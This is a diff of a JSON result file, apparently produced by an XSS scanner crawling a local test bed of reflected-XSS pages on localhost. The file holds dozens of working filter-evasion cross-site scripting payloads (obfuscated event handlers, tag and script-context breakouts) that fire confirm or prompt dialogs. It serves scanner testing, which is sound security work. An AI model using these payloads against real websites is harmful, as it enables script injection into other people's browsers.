@@ -1,212 +1,212 @@
 [
     {
-        "url": "http://localhost:7000/xss/reflect/js3",
+        "url": "http://localhost:9090/xss/reflect/js3_fp",
         "parameter": "in",
-        "payload": "<DETaILs%0doNToGgle%0d=%0dconfirm()%0dx>",
+        "payload": "<D3V%0aONmouSeoVER%0d=%0d[8].find(confirm)>v3dm0s",
         "confidence": 10,
         "mode": "crawl"
     },
     {
-        "url": "http://localhost:7000/xss/reflect/full1",
+        "url": "http://localhost:9090/xss/reflect/raw1",
         "parameter": "in",
-        "payload": "<a%0aoNMOUSeoveR+=+(prompt)``%0dx>v3dm0s",
+        "payload": "<a%0doNmoUSEoVeR%0a=%0a(prompt)``%0dx//v3dm0s",
         "confidence": 10,
         "mode": "crawl"
     },
     {
-        "url": "http://localhost:7000/xss/reflect/textarea2",
+        "url": "http://localhost:9090/xss/reflect/raw1_fp",
         "parameter": "in",
-        "payload": "<A/+/oNMoUseoveR%09=%09confirm()%0dx>v3dm0s",
+        "payload": "};[8].find(confirm)//\\",
+        "confidence": 7,
+        "mode": "crawl"
+    },
+    {
+        "url": "http://localhost:9090/xss/reflect/textarea2",
+        "parameter": "in",
+        "payload": "<DEtAilS%09ONTOggLE%0a=%0a(confirm)()//",
         "confidence": 10,
         "mode": "crawl"
     },
     {
-        "url": "http://localhost:7000/xss/reflect/enc2",
+        "url": "http://localhost:9090/xss/reflect/js4_dq",
         "parameter": "in",
-        "payload": "\\\";(confirm)()//",
+        "payload": "<D3v%0aoNPoInteReNteR%09=%09confirm()%0dx>v3dm0s",
+        "confidence": 10,
+        "mode": "crawl"
+    },
+    {
+        "url": "http://localhost:9090/xss/reflect/js_script_close",
+        "parameter": "in",
+        "payload": "<D3v/+/oNPointERentER%0d=%0d[8].find(confirm)%0dx>v3dm0s",
+        "confidence": 10,
+        "mode": "crawl"
+    },
+    {
+        "url": "http://localhost:9090/xss/reflect/onmouseover_div_unquoted_fp",
+        "parameter": "in",
+        "payload": "><A%0doNMOUSeOVER%0d=%0d(prompt)``>v3dm0s",
+        "confidence": 9,
+        "mode": "crawl"
+    },
+    {
+        "url": "http://localhost:9090/xss/reflect/enc2",
+        "parameter": "in",
+        "payload": "\\\";(a=prompt,a())//",
         "confidence": 6,
         "mode": "crawl"
     },
     {
-        "url": "http://localhost:7000/xss/reflect/js3_notags_fp",
+        "url": "http://localhost:9090/xss/reflect/onmouseover_unquoted_fp",
         "parameter": "in",
-        "payload": "<html%09OnmOuSeoVeR+=+(prompt)``//",
-        "confidence": 10,
-        "mode": "crawl"
-    },
-    {
-        "url": "http://localhost:7000/xss/reflect/textarea2_fp",
-        "parameter": "in",
-        "payload": "<hTML/+/OnpOinTerENTer%0a=%0aa=prompt,a()%0dx>",
-        "confidence": 10,
-        "mode": "crawl"
-    },
-    {
-        "url": "http://localhost:7000/xss/reflect/textarea1",
-        "parameter": "in",
-        "payload": "<DEtaIlS%0aontogGLE%0a=%0a[8].find(confirm)>",
-        "confidence": 10,
-        "mode": "crawl"
-    },
-    {
-        "url": "http://localhost:7000/xss/reflect/js6_sq",
-        "parameter": "in",
-        "payload": "<DEtAiLS/+/ONtogGLE%0d=%0da=prompt,a()//",
-        "confidence": 10,
-        "mode": "crawl"
-    },
-    {
-        "url": "http://localhost:7000/xss/reflect/js_script_close",
-        "parameter": "in",
-        "payload": "<DeTAils%0donPOiNtEreNtER%09=%09confirm()//",
-        "confidence": 10,
-        "mode": "crawl"
-    },
-    {
-        "url": "http://localhost:7000/xss/reflect/oneclick1",
-        "parameter": "in",
-        "payload": "\\\"/+/AUtofocUS/+/OnfOcUS=a=prompt,a()/+/\\\"",
-        "confidence": 7,
-        "mode": "crawl"
-    },
-    {
-        "url": "http://localhost:7000/xss/reflect/js3_notags",
-        "parameter": "in",
-        "payload": "<d3v/+/ONmOuseOVER%09=%09(confirm)()%0dx>v3dm0s",
-        "confidence": 10,
-        "mode": "crawl"
-    },
-    {
-        "url": "http://localhost:7000/xss/reflect/raw1",
-        "parameter": "in",
-        "payload": "<dETAiLS%0aonpOiNteREntEr+=+[8].find(confirm)//",
-        "confidence": 10,
-        "mode": "crawl"
-    },
-    {
-        "url": "http://localhost:7000/xss/reflect/doubq1",
-        "parameter": "in",
-        "payload": "<htML%0doNMoUSeOVer+=+(confirm)()//",
-        "confidence": 10,
-        "mode": "crawl"
-    },
-    {
-        "url": "http://localhost:7000/xss/reflect/js6_sq_combo1",
-        "parameter": "in",
-        "payload": "\\\"%0aaUtOfocuS%0aonfOcUs=(confirm)()%0a\\\"",
-        "confidence": 7,
-        "mode": "crawl"
-    },
-    {
-        "url": "http://localhost:7000/xss/reflect/textarea1_fp",
-        "parameter": "in",
-        "payload": "<d3v/+/OnmouSEOvER%0a=%0a(prompt)``>v3dm0s",
-        "confidence": 10,
-        "mode": "crawl"
-    },
-    {
-        "url": "http://localhost:7000/xss/reflect/raw1_fp",
-        "parameter": "in",
-        "payload": "};(prompt)``//\\",
-        "confidence": 7,
-        "mode": "crawl"
-    },
-    {
-        "url": "http://localhost:7000/xss/reflect/onmouseover_unquoted_fp",
-        "parameter": "in",
-        "payload": "><D3v%0aONPOINTerENTer%09=%09[8].find(confirm)%0dx>v3dm0s",
+        "payload": "><D3V%0dONPointEReNTER%0d=%0d(prompt)``%0dx>v3dm0s",
         "confidence": 9,
         "mode": "crawl"
     },
     {
-        "url": "http://localhost:7000/xss/reflect/js3_fp",
+        "url": "http://localhost:9090/xss/reflect/onmouseover_div_unquoted",
         "parameter": "in",
-        "payload": "<htML/+/OnmoUseOVer%0a=%0a(confirm)()%0dx>",
-        "confidence": 10,
-        "mode": "crawl"
-    },
-    {
-        "url": "http://localhost:7000/xss/reflect/js4_dq_fp",
-        "parameter": "in",
-        "payload": "<HtML/+/onpoINTERentER%0a=%0aconfirm()//",
-        "confidence": 10,
-        "mode": "crawl"
-    },
-    {
-        "url": "http://localhost:7000/xss/reflect/js4_dq",
-        "parameter": "in",
-        "payload": "<d3v%09OnmOUSEOVeR%0a=%0aconfirm()>v3dm0s",
-        "confidence": 10,
-        "mode": "crawl"
-    },
-    {
-        "url": "http://localhost:7000/xss/reflect/onmouseover_unquoted",
-        "parameter": "in",
-        "payload": "><D3v%0dOnpOINteRenTEr%0d=%0d(prompt)``>v3dm0s",
+        "payload": "><d3v/+/oNpointerenTer+=+a=prompt,a()%0dx>v3dm0s",
         "confidence": 9,
         "mode": "crawl"
     },
     {
-        "url": "http://localhost:7000/xss/reflect/rs1",
+        "url": "http://localhost:9090/xss/reflect/onmouseover",
         "parameter": "in",
-        "payload": "<html%0aONPoINTeREnTEr%0d=%0d(prompt)``//",
-        "confidence": 10,
-        "mode": "crawl"
-    },
-    {
-        "url": "http://localhost:7000/xss/reflect/onmouseover",
-        "parameter": "in",
-        "payload": "\"><D3V%0aonMOuseoVeR+=+[8].find(confirm)%0dx>v3dm0s",
+        "payload": "\"><d3V%0dOnpoinTerEntER%09=%09confirm()>v3dm0s",
         "confidence": 9,
         "mode": "crawl"
     },
     {
-        "url": "http://localhost:7000/xss/reflect/backslash1",
+        "url": "http://localhost:9090/xss/reflect/onmouseover_unquoted",
         "parameter": "in",
-        "payload": "<a%0aOnpOInTErentER+=+a=prompt,a()//v3dm0s",
-        "confidence": 10,
-        "mode": "crawl"
-    },
-    {
-        "url": "http://localhost:7000/xss/reflect/onmouseover_div_unquoted",
-        "parameter": "in",
-        "payload": "><a%09onPointErEnTER%0a=%0aconfirm()>v3dm0s",
+        "payload": "><D3v%0dOnPOinTereNTEr%0a=%0aa=prompt,a()%0dx>v3dm0s",
         "confidence": 9,
         "mode": "crawl"
     },
     {
-        "url": "http://localhost:7000/xss/reflect/basic_in_tag",
+        "url": "http://localhost:9090/xss/reflect/js3_notags_fp",
         "parameter": "in",
-        "payload": "<D3v/+/OnmOUseoVEr%0d=%0d(prompt)``%0dx>v3dm0s",
+        "payload": "<HTml%09ONMOUSEovER%0a=%0aconfirm()>",
         "confidence": 10,
         "mode": "crawl"
     },
     {
-        "url": "http://localhost:7000/xss/reflect/onmouseover_div_unquoted_fp",
+        "url": "http://localhost:9090/xss/reflect/basic_in_tag",
         "parameter": "in",
-        "payload": "><d3v%0aONmouSeoVER%0a=%0a(prompt)``>v3dm0s",
-        "confidence": 9,
-        "mode": "crawl"
-    },
-    {
-        "url": "http://localhost:7000/xss/reflect/js3_search_fp",
-        "parameter": "in",
-        "payload": "</TItLe><DETAIls%0aONpOIntErENter%0d=%0dconfirm()%0dx//",
+        "payload": "<HtML/+/oNPoiNtErENTer%0a=%0a(confirm)()>",
         "confidence": 10,
         "mode": "crawl"
     },
     {
-        "url": "http://localhost:7000/xss/reflect/enc2_fp",
+        "url": "http://localhost:9090/xss/reflect/backslash1",
         "parameter": "in",
-        "payload": "\\\";(confirm)()//",
+        "payload": "<DETAIls/+/ONtOGGlE%0a=%0a(confirm)()%0dx//",
+        "confidence": 10,
+        "mode": "crawl"
+    },
+    {
+        "url": "http://localhost:9090/xss/reflect/textarea1_fp",
+        "parameter": "in",
+        "payload": "<Html%09ONpOinTerENter+=+confirm()//",
+        "confidence": 10,
+        "mode": "crawl"
+    },
+    {
+        "url": "http://localhost:9090/xss/reflect/textarea2_fp",
+        "parameter": "in",
+        "payload": "<dEtaILs%09OnpoiNtERentER%09=%09(prompt)``//",
+        "confidence": 10,
+        "mode": "crawl"
+    },
+    {
+        "url": "http://localhost:9090/xss/reflect/textarea1",
+        "parameter": "in",
+        "payload": "<D3v/+/ONMOuSEOver%09=%09a=prompt,a()>v3dm0s",
+        "confidence": 10,
+        "mode": "crawl"
+    },
+    {
+        "url": "http://localhost:9090/xss/reflect/doubq1",
+        "parameter": "in",
+        "payload": "<D3V%09ONpoiNTereNTeR+=+[8].find(confirm)%0dx>v3dm0s",
+        "confidence": 10,
+        "mode": "crawl"
+    },
+    {
+        "url": "http://localhost:9090/xss/reflect/js4_dq_fp",
+        "parameter": "in",
+        "payload": "<A%09onmouSeoveR%09=%09(confirm)()>v3dm0s",
+        "confidence": 10,
+        "mode": "crawl"
+    },
+    {
+        "url": "http://localhost:9090/xss/reflect/js3_search_fp",
+        "parameter": "in",
+        "payload": "</STyLe><A/+/oNpoiNTErEntER%0d=%0d(confirm)()%0dx>v3dm0s",
+        "confidence": 10,
+        "mode": "crawl"
+    },
+    {
+        "url": "http://localhost:9090/xss/reflect/rs1",
+        "parameter": "in",
+        "payload": "<hTml%09OnPOInTErEnTEr%09=%09confirm()%0dx//",
+        "confidence": 10,
+        "mode": "crawl"
+    },
+    {
+        "url": "http://localhost:9090/xss/reflect/js3",
+        "parameter": "in",
+        "payload": "<deTaILs%0dONPOinterEnteR+=+confirm()>",
+        "confidence": 10,
+        "mode": "crawl"
+    },
+    {
+        "url": "http://localhost:9090/xss/reflect/enc2_fp",
+        "parameter": "in",
+        "payload": "\\\";(a=prompt,a())//",
         "confidence": 6,
         "mode": "crawl"
     },
     {
-        "url": "http://localhost:7000/xss/reflect/js6_sq_fp",
+        "url": "http://localhost:9090/xss/reflect/oneclick1",
         "parameter": "in",
-        "payload": "\\\"%0dAuTOFocUS%0donFOcUS=confirm()%0d\\\"",
+        "payload": "\\\"%0aAutOfOCUs%0aonfOcus=[8].find(confirm)%0a\\\"",
         "confidence": 7,
+        "mode": "crawl"
+    },
+    {
+        "url": "http://localhost:9090/xss/reflect/full1",
+        "parameter": "in",
+        "payload": "<DeTAils%0donpoiNTERentER%0d=%0d[8].find(confirm)%0dx//",
+        "confidence": 10,
+        "mode": "crawl"
+    },
+    {
+        "url": "http://localhost:9090/xss/reflect/js6_sq_fp",
+        "parameter": "in",
+        "payload": "\\\"%09AUtofOCuS%09OnfOcUS=confirm()%09\\\"",
+        "confidence": 7,
+        "mode": "crawl"
+    },
+    {
+        "url": "http://localhost:9090/xss/reflect/js3_notags",
+        "parameter": "in",
+        "payload": "<a%0aoNPOIntErEnTER%0a=%0a(prompt)``>v3dm0s",
+        "confidence": 10,
+        "mode": "crawl"
+    },
+    {
+        "url": "http://localhost:9090/xss/reflect/js6_sq_combo1",
+        "parameter": "in",
+        "payload": "'};(prompt)``//\\",
+        "confidence": 7,
+        "mode": "crawl"
+    },
+    {
+        "url": "http://localhost:9090/xss/reflect/js6_sq",
+        "parameter": "in",
+        "payload": "<d3v%09OnMoUSEOVer%0d=%0dconfirm()%0dx>v3dm0s",
+        "confidence": 10,
         "mode": "crawl"
     }
 ]
